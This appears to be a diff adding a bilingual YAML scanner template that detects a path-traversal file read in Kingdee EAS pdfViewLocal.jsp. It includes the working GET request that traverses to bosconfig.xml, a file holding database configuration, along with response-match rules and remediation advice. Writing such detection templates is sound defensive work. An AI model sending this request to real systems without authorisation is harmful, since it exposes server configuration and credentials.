@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-kingdee-eas-pdfviewlocal
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /easweb/logout/../cp/dm/pdfViewLocal.jsp?path=../config/bosconfig.xml
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 'pdfViewLocal.jsp path 参数穿越读取 BOS 配置文件'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      cacheLazyLoad
+      xml
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+Fingerprint: '金蝶EAS'
+Lang: [java]
+Tags: [fileread]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶 EAS pdfViewLocal.jsp 任意文件读取
+    Description: |
+      金蝶 EAS /easweb/logout/../cp/dm/pdfViewLocal.jsp 的 path 参数未过滤，借助 logout 目录穿越可读取服务器任意文件（如 ../config/bosconfig.xml，内含数据库与 BOS 配置信息）。
+      判定依据：读取 bosconfig.xml 时响应包含 cacheLazyLoad 配置特征，非仅凭 200。
+      已知边界：以 bosconfig.xml 可读场景验证；不同部署目录需调整穿越深度；已修补的版本不命中。金蝶天燕 ApusicServer 同路径同名接口与本次为同一探测向量，未重复收录。
+    Solution: |
+      升级金蝶官方补丁；对 path 参数做白名单校验并禁止穿越字符。
+    AffectedProducts: 金蝶 EAS
+  en:
+    Name: Kingdee EAS pdfViewLocal.jsp Arbitrary File Read
+    Description: |
+      The path parameter of Kingdee EAS /easweb/logout/../cp/dm/pdfViewLocal.jsp is unfiltered; traversal via logout reads arbitrary files such as ../config/bosconfig.xml containing DB and BOS configuration.
+      Detection: cacheLazyLoad markers in the response when reading bosconfig.xml, not status-code-only.
+      Limits: bosconfig.xml readable scenario; traversal depth may need adjusting; patched builds do not match. The identical ApusicServer endpoint shares this vector and is not duplicated.
+    Solution: |
+      Apply Kingdee patch; whitelist path and reject traversal.
+    AffectedProducts: Kingdee EAS
